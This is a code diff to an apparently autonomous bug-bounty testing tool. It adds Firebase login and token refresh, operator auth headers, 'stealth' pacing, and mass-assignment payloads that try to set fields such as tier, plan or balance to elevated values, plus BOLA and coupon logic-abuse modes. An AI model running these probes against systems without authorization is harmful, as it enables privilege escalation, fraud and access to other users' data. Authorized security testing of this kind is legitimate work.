@@ -50,6 +50,32 @@ import httpx
 
 USER_AGENT = os.environ.get("REDLOOM_USER_AGENT") or "redloom-tier2-auth/0.1"
 
+
+def _required_headers_from_env() -> dict[str, str]:
+    """Program-required HTTP headers exported by the runner (env REDLOOM_HTTP_REQUIRED_HEADERS,
+    JSON object). Empty when unset/invalid. Mirrors harness.tools.race_engine so every tool
+    honors the same bounty-program header contract (e.g. BP-0002 requires the researcher email
+    in User-Agent on every request to the target)."""
+    raw = os.environ.get("REDLOOM_HTTP_REQUIRED_HEADERS", "").strip()
+    if not raw:
+        return {}
+    try:
+        data = json.loads(raw)
+    except (ValueError, TypeError):
+        return {}
+    if not isinstance(data, dict):
+        return {}
+    return {str(k): str(v) for k, v in data.items()}
+
+
+REQUIRED_HEADERS = _required_headers_from_env()
+
+# Client-level default headers: guarantee the mandated User-Agent (and any other program-required
+# header) is present on EVERY request, including bare `_bounded(client, "GET", url)` calls that
+# pass no per-request headers. Per-request headers still override these where set (same value).
+DEFAULT_HEADERS = {"User-Agent": USER_AGENT}
+DEFAULT_HEADERS.update(REQUIRED_HEADERS)
+
 # ---------------------------------------------------------------- vocabulary
 
 # OpenAPI/docs locations worth one cheap GET each (schema-first discovery per research brief §2).
@@ -90,6 +116,9 @@ MASS_ASSIGN_FIELDS: tuple[tuple[str, object], ...] = (
     ("is_verified", True),
     ("verified", True),
     ("plan", "premium"),
+    ("tier", "pro"),
+    ("subscription", "pro"),
+    ("entitlement", "pro"),
     ("status", "active"),
     ("balance", 999999.99),
     ("credits", 999999),
@@ -169,14 +198,112 @@ def _request_kwargs(ident: dict | None) -> dict:
         return {}
     headers = {"User-Agent": USER_AGENT}
     if ident.get("token"):
-        headers["Authorization"] = f"{ident.get('scheme') or 'Bearer'} {ident['token']}".strip()
+        name = ident.get("header_name") or "Authorization"
+        if ident.get("scheme"):
+            headers[name] = f"{ident['scheme']} {ident['token']}"
+        else:
+            headers[name] = str(ident["token"])  # verbatim: no invented scheme
     if ident.get("cookie"):
         headers["Cookie"] = ident["cookie"]
+    for name, value in (ident.get("extra_headers") or {}).items():
+        headers[name] = value
     return {"headers": headers}
 
 
-def _env_identity(prefix: str) -> dict | None:
-    token = os.environ.get(f"BH_AUTH_TOKEN_{prefix}", "").strip()
+def _identity_from_auth_header(raw: str | None) -> dict | None:
+    """Build a request identity from an operator/orchestrator supplied auth header value.
+
+    Accepts the forms produced by the planner (``Authorization: Bearer <tok>``), a bare
+    ``Bearer <tok>``, or a raw token. Lets BOLA/mass-assignment/logic-abuse run authenticated
+    even when no prior bootstrap persisted a state-file identity.
+
+    Also honours the header *name* so a decided credential shape survives the hand-off:
+    ``Cookie: sid=…`` becomes a cookie identity, ``X-Auth-Token: …`` is sent under that exact
+    name without a bogus ``Bearer`` prefix, and ``;;``-separated pairs add extra headers
+    (Google API gateways need ``Authorization`` plus ``X-Goog-AuthUser``).
+    """
+    raw = (raw or "").strip()
+    if not raw:
+        return None
+    chunks = [c.strip() for c in raw.split(";;") if c.strip()]
+    if not chunks:
+        return None
+    value = chunks[0]
+    header_name = "Authorization"
+    if ":" in value and not value.lower().startswith(("bearer ", "token ", "jwt ")):
+        name, _, rest = value.partition(":")
+        name = name.strip()
+        if name and " " not in name:  # a real "Name: value" pair
+            header_name, value = name, rest.strip()
+    ident: dict = {"obtained_via": "operator_flag"}
+    if header_name.lower() == "authorization":
+        scheme, token = "Bearer", value
+        parts = value.split(None, 1)
+        if len(parts) == 2 and parts[0].lower() in ("bearer", "token", "jwt"):
+            # Canonical casing: "JWT" must not become "Jwt" (schemes are matched literally).
+            scheme, token = {"bearer": "Bearer", "token": "Token", "jwt": "JWT"}[parts[0].lower()], parts[1].strip()
+        token = token.strip()
+        if not token:
+            return None
+        ident.update({"kind": "token", "scheme": scheme, "token": token})
+    elif header_name.lower() == "cookie":
+        if not value:
+            return None
+        ident.update({"kind": "cookie", "cookie": value})
+    else:
+        if not value:
+            return None
+        ident.update({"kind": "token", "scheme": "", "token": value, "header_name": header_name})
+    extra = {}
+    for pair in chunks[1:]:
+        name, _, rest = pair.partition(":")
+        name, rest = name.strip(), rest.strip()
+        if name and " " not in name and rest:
+            extra[name] = rest
+    if extra:
+        ident["extra_headers"] = extra
+    return ident
+
+
+def _resolve_identity(state: dict, auth_header: str | None) -> dict | None:
+    """State-file identity wins; otherwise fall back to an explicit ``--auth-header`` session."""
+    ident = state.get("identity_a") if isinstance(state, dict) else None
+    if ident and (ident.get("token") or ident.get("cookie")):
+        return ident
+    return _identity_from_auth_header(auth_header)
+
+
+def _coerce_value(raw: object) -> object:
+    """Coerce a CLI string into bool/int/float/list/dict/None where it unambiguously parses."""
+    if not isinstance(raw, str):
+        return raw
+    s = raw.strip()
+    low = s.lower()
+    if low in ("true", "false"):
+        return low == "true"
+    if low in ("null", "none"):
+        return None
+    try:
+        return int(s)
+    except ValueError:
+        pass
+    try:
+        return float(s)
+    except ValueError:
+        pass
+    if s[:1] in ("{", "[", '"'):
+        try:
+            return json.loads(s)
+        except (json.JSONDecodeError, ValueError):
+            pass
+    return s
+
+
+def _env_identity(prefix: str, override_token: str = "") -> dict | None:
+    # A freshly minted override (from refreshToken self-heal) WINS over a possibly-stale injected
+    # idToken env: the orchestrator freezes BH_AUTH_TOKEN_* for the whole mission, so after the ~1h
+    # JWT expiry only the refreshed value is actually valid.
+    token = (override_token or "").strip() or os.environ.get(f"BH_AUTH_TOKEN_{prefix}", "").strip()
     user = os.environ.get(f"BH_AUTH_USER_{prefix}", "").strip()
     pw = os.environ.get(f"BH_AUTH_PASS_{prefix}", "").strip()
     if token:
@@ -360,6 +487,78 @@ def _auth_failure_reason(status: int, body: str) -> str:
     return "error"
 
 
+def _try_firebase_signin(target: str, client, email: str, password: str, firebase_key: str,
+                         deadline: float, pause_s: float) -> tuple[dict | None, str, int]:
+    """Exchange an EXISTING account email/password for a Firebase idToken.
+
+    ``accounts:signUp`` (used by the JS-mined registration flow) rejects an already
+    registered email with ``EMAIL_EXISTS`` and mints no token, so an operator-forwarded
+    password for a pre-existing account must go through ``signInWithPassword`` instead.
+    Returns ``(identity|None, reason, requests_used)``.
+    """
+    if not firebase_key or not email or not password:
+        return None, "no_firebase_key", 0
+    if _expired(deadline):
+        return None, "deadline", 0
+    url = "https://identitytoolkit.googleapis.com/v1/accounts:signInWithPassword?key=" + firebase_key
+    try:
+        r = _bounded(client, "POST", url,
+                     headers={"User-Agent": USER_AGENT, "Accept": "application/json"},
+                     json={"email": email, "password": password, "returnSecureToken": True})
+    except httpx.HTTPError:
+        return None, "firebase_unreachable", 1
+    time.sleep(pause_s)
+    if r.status_code in (200, 201):
+        got = _extract_credential(r)
+        if got:
+            got["email"] = email
+            got["password"] = password
+            got["obtained_via"] = "firebase:signInWithPassword"
+            got["auth_provider"] = "firebase"
+            return got, "", 1
+        return None, "no_credential", 1
+    return None, "firebase_signin_rejected", 1
+
+
+def _refresh_firebase_idtoken(client, refresh_token: str, firebase_key: str,
+                              deadline: float, pause_s: float) -> tuple[dict | None, str, int]:
+    """Exchange a Firebase refreshToken for a fresh idToken (securetoken.googleapis.com/v1/token).
+
+    Firebase idTokens expire after ~1h; a multi-hour autonomous run would otherwise lose its
+    session at the auth wall. An operator-forwarded refreshToken lets the tool self-heal.
+    Returns ``(identity|None, reason, requests_used)``.
+    """
+    if not firebase_key or not refresh_token:
+        return None, "no_refresh_input", 0
+    if _expired(deadline):
+        return None, "deadline", 0
+    url = "https://securetoken.googleapis.com/v1/token?key=" + firebase_key
+    try:
+        r = _bounded(client, "POST", url,
+                     headers={"User-Agent": USER_AGENT, "Accept": "application/json"},
+                     json={"grant_type": "refresh_token", "refresh_token": refresh_token})
+    except httpx.HTTPError:
+        return None, "firebase_unreachable", 1
+    time.sleep(pause_s)
+    if r.status_code in (200, 201):
+        got = _extract_credential(r)
+        if got:
+            # Keep the rotated refreshToken so later re-runs can refresh again.
+            try:
+                nb = r.json()
+                if isinstance(nb, dict):
+                    rt = nb.get("refresh_token") or nb.get("refreshToken")
+                    if isinstance(rt, str) and len(rt) >= 16:
+                        got["refresh_token"] = rt
+            except (json.JSONDecodeError, UnicodeDecodeError, AttributeError):
+                pass
+            got["obtained_via"] = "firebase:refreshToken"
+            got["auth_provider"] = "firebase"
+            return got, "", 1
+        return None, "no_credential", 1
+    return None, "firebase_refresh_rejected", 1
+
+
 def _try_auth_post(target: str, client, path: str, ident: dict, deadline: float, pause_s: float, firebase_key: str = "") -> tuple[dict | None, str, int]:
     """Attempt one auth flow for one identity at one path. Returns (identity|None, reason, requests_used)."""
     origin = _origin(target)
@@ -436,21 +635,75 @@ def mode_bootstrap(target: str, client, *, timeout_s: float, deadline: float, st
     assets: list[dict] = []
     state = _load_state(origin, state_file)
 
+    # 0) Firebase refreshToken self-heal: an operator-forwarded long-lived refreshToken mints a
+    #    live idToken here so a multi-hour run never loses its session at the ~1h idToken expiry.
+    #    This EXCHANGES a supplied credential (not network discovery), so the operator path below
+    #    still "never touches the network to discover" identities. The rotated refreshToken is
+    #    attached to the identity so it persists to the 0600 state file for the NEXT run.
+    fb_key_env = os.environ.get("BH_AUTH_FIREBASE_KEY", "").strip()
+    minted: dict[str, str] = {}
+    minted_rt: dict[str, str] = {}
+    if fb_key_env:
+        for prefix in ("A", "B"):
+            rt = os.environ.get(f"BH_AUTH_REFRESH_TOKEN_{prefix}", "").strip() or str(
+                (state.get(f"identity_{prefix.lower()}") or {}).get("refresh_token", "") if isinstance(state, dict) else "")
+            if not rt:
+                continue
+            fresh, _rr, _ru = _refresh_firebase_idtoken(client, rt, fb_key_env, deadline, pause)
+            signals["requests"] = int(signals["requests"]) + int(_ru)
+            if fresh and fresh.get("token"):
+                minted[prefix] = fresh["token"]
+                if fresh.get("refresh_token"):
+                    minted_rt[prefix] = fresh["refresh_token"]
+                signals["auth_token_source"] = "firebase_refresh_token"
+
     # 1) operator-supplied credentials always win (never touch network to discover them).
-    ident_a = _env_identity("A")
-    ident_b = _env_identity("B")
+    ident_a = _env_identity("A", override_token=minted.get("A", ""))
+    ident_b = _env_identity("B", override_token=minted.get("B", ""))
+    if ident_a and minted_rt.get("A"):
+        ident_a["refresh_token"] = minted_rt["A"]
+    if ident_b and minted_rt.get("B"):
+        ident_b["refresh_token"] = minted_rt["B"]
     if ident_a:
+
         ident_a["obtained_via"] = ident_a.get("obtained_via") or "operator_env"
         # Password-kind operator creds still need one login to mint a usable token/cookie.
         login_url = os.environ.get("BH_AUTH_LOGIN_URL", "").strip()
+        fb_key = os.environ.get("BH_AUTH_FIREBASE_KEY", "").strip()
+        login_attempts = 0  # creds actually POSTed somewhere (drives the honest failure reason)
         for prefix, ident in (("A", ident_a), ("B", ident_b)):
             if ident and ident.get("kind") == "password":
                 got = None
                 for p in ([login_url] if login_url else list(LOGIN_VOCAB[:4])):
                     got, _reason, _used = _try_auth_post(target, client, p, ident, deadline, pause)
+                    signals["requests"] = int(signals["requests"]) + int(_used)
+                    login_attempts += int(_used)
                     if got:
                         got["obtained_via"] = "operator_env_login"
                         break
+                if not got:
+                    # Native login vocabulary minted nothing - many modern SPAs authenticate
+                    # through Firebase Identity Toolkit, whose API key is a public JS client
+                    # constant. Resolve it (env override first, then JS mining) and sign in the
+                    # pre-existing account via signInWithPassword (signUp would hit EMAIL_EXISTS).
+                    # Key discovery is RECON (GETs), not a login attempt, so it does not change
+                    # whether the operator's credentials were ever submitted.
+                    if not fb_key:
+                        try:
+                            _lit, _tpl, mined = _mine_js_routes(target, client, deadline, pause, signals)
+                            if mined:
+                                fb_key = mined
+                        except Exception:
+                            pass
+                    if fb_key:
+                        signals["firebase_key_fingerprint"] = _fingerprint(fb_key)
+                        got, _fr, _fu = _try_firebase_signin(
+                            target, client, ident.get("email", ""), ident.get("password", ""),
+                            fb_key, deadline, pause)
+                        signals["requests"] = int(signals["requests"]) + int(_fu)
+                        login_attempts += int(_fu)
+                        if got:
+                            got["obtained_via"] = "operator_env_firebase_signin"
                 if prefix == "A":
                     ident_a = got
                 else:
@@ -463,8 +716,23 @@ def mode_bootstrap(target: str, client, *, timeout_s: float, deadline: float, st
             signals["state_file"] = path
             return {"endpoints": endpoints, "params": params, "assets": assets, "candidate_findings": [], "signals": signals}
         signals["auth_mode"] = "unavailable"
-        signals["reason"] = "env_credentials_login_failed"
-        signals["hint"] = "operator-provided user/pass rejected by every login candidate"
+        if login_attempts > 0:
+            signals["reason"] = "env_credentials_login_failed"
+            signals["hint"] = (
+                f"operator-provided user/pass was submitted across {login_attempts} login "
+                "attempt(s) but no candidate returned a usable token/cookie; the login flow may "
+                "require interactive, SSO/OIDC, or an out-of-scope login host (supply a session "
+                "token via BH_AUTH_TOKEN_A, set BH_AUTH_LOGIN_URL, or set BH_AUTH_FIREBASE_KEY to "
+                "the Firebase web API key if the app authenticates via Firebase Auth)"
+            )
+        else:
+            signals["reason"] = "login_endpoint_unreachable"
+            signals["hint"] = (
+                "no login endpoint was reachable for operator-provided credentials (0 login "
+                "attempts issued); the authentication host may be out of scope for this target - "
+                "supply a session token via BH_AUTH_TOKEN_A, set BH_AUTH_LOGIN_URL, or set "
+                "BH_AUTH_FIREBASE_KEY if the app authenticates via Firebase Auth"
+            )
         return {"endpoints": endpoints, "params": params, "assets": assets, "candidate_findings": [], "signals": signals}
 
     if not allow_write:
@@ -704,13 +972,16 @@ def _build_object_urls(target: str, client, state: dict, endpoint_list: list[str
 
 
 def mode_bola(target: str, client, *, timeout_s: float, deadline: float, stealth: bool = False,
-              state_file: str | None = None, endpoint_list: list[str] | None = None, **_: object) -> dict:
+              state_file: str | None = None, endpoint_list: list[str] | None = None,
+              user_id: str | None = None, auth_header: str | None = None, **_: object) -> dict:
     origin = _origin(target)
     pause = 2.5 if stealth else 0.2
     signals: dict = {"mode": "bola"}
+    if user_id:
+        signals["bola_user_id"] = user_id
     candidates: list[dict] = []
     state = _load_state(origin, state_file)
-    ident_a = state.get("identity_a")
+    ident_a = _resolve_identity(state, auth_header)
     ident_b = state.get("identity_b")
     if not ident_a or not (ident_a.get("token") or ident_a.get("cookie")):
         signals["bola_skipped"] = "no_identity"
@@ -788,7 +1059,8 @@ def _values_equal(a: object, b: object) -> bool:
 
 def mode_mass_assign(target: str, client, *, timeout_s: float, deadline: float, stealth: bool = False,
                      state_file: str | None = None, allow_write: bool = False,
-                     endpoint_list: list[str] | None = None, **_: object) -> dict:
+                     endpoint_list: list[str] | None = None, escalation_field: str | None = None,
+                     escalation_value: object = None, auth_header: str | None = None, **_: object) -> dict:
     origin = _origin(target)
     pause = 2.5 if stealth else 0.2
     signals: dict = {"mode": "mass_assign"}
@@ -797,10 +1069,19 @@ def mode_mass_assign(target: str, client, *, timeout_s: float, deadline: float, 
         signals["mass_assign_skipped"] = "write_not_allowed"
         return {"endpoints": [], "params": [], "assets": [], "candidate_findings": [], "signals": signals}
     state = _load_state(origin, state_file)
-    ident_a = state.get("identity_a")
+    ident_a = _resolve_identity(state, auth_header)
     if not ident_a or not (ident_a.get("token") or ident_a.get("cookie")):
         signals["mass_assign_skipped"] = "no_identity"
         return {"endpoints": [], "params": [], "assets": [], "candidate_findings": [], "signals": signals}
+    if ident_a.get("obtained_via") == "operator_flag":
+        signals["identity_source"] = "auth_header"
+
+    # Reward-qualifying field supplied by the orchestrator is tested FIRST, ahead of generic fields.
+    fields = list(MASS_ASSIGN_FIELDS)
+    if escalation_field:
+        val = _coerce_value(escalation_value) if escalation_value is not None else "pro"
+        fields = [(escalation_field, val)] + [(f, v) for (f, v) in fields if f != escalation_field]
+        signals["escalation_target"] = f"{escalation_field}={val}"
 
     literals = state.get("js_literals") or []
     ep_candidates = endpoint_list or [l for l in literals if PROFILE_PATH_RE.search(l)]
@@ -826,8 +1107,8 @@ def mode_mass_assign(target: str, client, *, timeout_s: float, deadline: float, 
         if not isinstance(base_json, dict):
             continue
         signals.setdefault("profile_endpoints", []).append(url)
-        for field, value in MASS_ASSIGN_FIELDS:
-            if tested_fields >= 6 or _expired(deadline):
+        for field, value in fields:
+            if tested_fields >= 8 or _expired(deadline):
                 break
             if field in base_json and _values_equal(base_json[field], value):
                 continue  # already elevated; injecting proves nothing
@@ -882,7 +1163,8 @@ def mode_mass_assign(target: str, client, *, timeout_s: float, deadline: float, 
 
 def mode_logic_abuse(target: str, client, *, timeout_s: float, deadline: float, stealth: bool = False,
                      state_file: str | None = None, allow_write: bool = False,
-                     endpoint_list: list[str] | None = None, **_: object) -> dict:
+                     endpoint_list: list[str] | None = None, escalation_field: str | None = None,
+                     escalation_value: object = None, auth_header: str | None = None, **_: object) -> dict:
     origin = _origin(target)
     pause = 2.5 if stealth else 0.2
     signals: dict = {"mode": "logic_abuse"}
@@ -891,10 +1173,16 @@ def mode_logic_abuse(target: str, client, *, timeout_s: float, deadline: float, 
         signals["logic_abuse_skipped"] = "write_not_allowed"
         return {"endpoints": [], "params": [], "assets": [], "candidate_findings": [], "signals": signals}
     state = _load_state(origin, state_file)
-    ident_a = state.get("identity_a")
+    ident_a = _resolve_identity(state, auth_header)
     if not ident_a or not (ident_a.get("token") or ident_a.get("cookie")):
         signals["logic_abuse_skipped"] = "no_identity"
         return {"endpoints": [], "params": [], "assets": [], "candidate_findings": [], "signals": signals}
+    if ident_a.get("obtained_via") == "operator_flag":
+        signals["identity_source"] = "auth_header"
+    if escalation_field:
+        val = _coerce_value(escalation_value) if escalation_value is not None else "pro"
+        signals["escalation_target"] = f"{escalation_field}={val}"
+        signals["escalation_note"] = "attribute escalation is exercised by --mode mass_assign"
 
     literals = state.get("js_literals") or []
     coupon_urls = [e if "://" in e else urljoin(origin + "/", e.lstrip("/"))
@@ -1008,14 +1296,18 @@ MODES = {
 
 def run_tier2(target: str, *, mode: str = "bootstrap", timeout_s: float = 15.0,
               stealth: bool = False, budget_s: float = 105.0, allow_write: bool = False,
-              state_file: str | None = None, endpoint_list: list[str] | None = None) -> dict:
+              state_file: str | None = None, endpoint_list: list[str] | None = None,
+              escalation_field: str | None = None, escalation_value: object = None,
+              auth_header: str | None = None, user_id: str | None = None) -> dict:
     if mode not in MODES:
         raise ValueError(f"unknown mode '{mode}' (choose: {', '.join(MODES)})")
     deadline = time.monotonic() + max(15.0, budget_s)
-    with httpx.Client(follow_redirects=False, timeout=timeout_s, verify=True) as client:
+    with httpx.Client(headers=DEFAULT_HEADERS, follow_redirects=False, timeout=timeout_s, verify=True) as client:
         return MODES[mode](
             target, client, timeout_s=timeout_s, deadline=deadline, stealth=stealth,
             state_file=state_file, allow_write=allow_write, endpoint_list=endpoint_list,
+            escalation_field=escalation_field, escalation_value=escalation_value,
+            auth_header=auth_header, user_id=user_id,
         )
 
 
@@ -1031,13 +1323,22 @@ def main(argv: list[str] | None = None) -> int:
                         help="permit state-changing requests (registration, PATCH/PUT); planner tiers mark these INTRUSIVE")
     parser.add_argument("--state-file", default=None, help="identity state file (default $BH_AUTH_STATE_DIR/<origin-hash>.json)")
     parser.add_argument("--endpoints", default=None, help="comma-separated object/checkout endpoint URLs to target explicitly")
+    parser.add_argument("--escalation-field", default=None,
+                        help="reward-qualifying attribute to escalate (e.g. tier, plan, role); tested first in mass_assign")
+    parser.add_argument("--escalation-value", default=None,
+                        help="value to escalate --escalation-field to (e.g. pro, admin); coerced to bool/int/float/json when possible")
+    parser.add_argument("--auth-header", default=None,
+                        help="explicit session credential ('Authorization: Bearer <tok>' or raw token) when no bootstrap state exists")
+    parser.add_argument("--user-id", default=None, help="object/subject id for the BOLA oracle")
     parser.add_argument("target", help="Target HTTP/HTTPS URL or hostname")
     args = parser.parse_args(argv)
     endpoint_list = [e.strip() for e in (args.endpoints or "").split(",") if e.strip()] or None
     try:
         result = run_tier2(args.target, mode=args.mode, timeout_s=args.timeout, stealth=args.stealth,
                            budget_s=args.budget_s, allow_write=args.allow_write,
-                           state_file=args.state_file, endpoint_list=endpoint_list)
+                           state_file=args.state_file, endpoint_list=endpoint_list,
+                           escalation_field=args.escalation_field, escalation_value=args.escalation_value,
+                           auth_header=args.auth_header, user_id=args.user_id)
         print(json.dumps(result))
         return 0
     except Exception as exc:  # contract: machine-readable failure, exit 1
